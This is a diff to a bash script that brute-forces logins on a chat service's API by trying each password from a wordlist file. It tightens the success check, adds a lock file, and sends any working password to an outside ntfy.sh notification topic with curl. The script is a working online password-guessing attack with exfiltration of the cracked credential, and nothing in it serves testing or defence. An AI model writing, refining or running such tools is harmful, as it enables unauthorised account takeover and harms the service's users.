@@ -1,6 +1,9 @@
 #!/bin/bash
 API="https://anonim.chat/api/1.2/users/login?cookie"
 TOPIC="${TOPIC:-alaa-all1a-9f3k2}"
+norm() { printf '%s' "$1" | tr -d ' \n\r\t'; }
+is_hit() { case "$(norm "$1")" in *'"success":true'*) return 0 ;; *) return 1 ;; esac; }
+
 while IFS= read -r pw; do
   [ -s found.flag ] && break
   while :; do
@@ -13,15 +16,11 @@ while IFS= read -r pw; do
     break
   done
   body=$(cat /tmp/b)
-  case "$body" in
-    *Incorrect*|*"at least 6"*|*maintenance*|*"field is required"*) ;;
-    *)
+  if is_hit "$body"; then
+    if mkdir found.lock 2>/dev/null; then
       printf '%s' "$pw" > found.flag
-      for i in 1 2 3; do
-        curl -s -d "FOUND: $pw" "https://ntfy.sh/$TOPIC" >/dev/null
-        sleep 1
-      done
-      ;;
-  esac
+      curl -s -d "FOUND: $pw" "https://ntfy.sh/$TOPIC" >/dev/null
+    fi
+  fi
   sleep 0.03
 done < "$1"
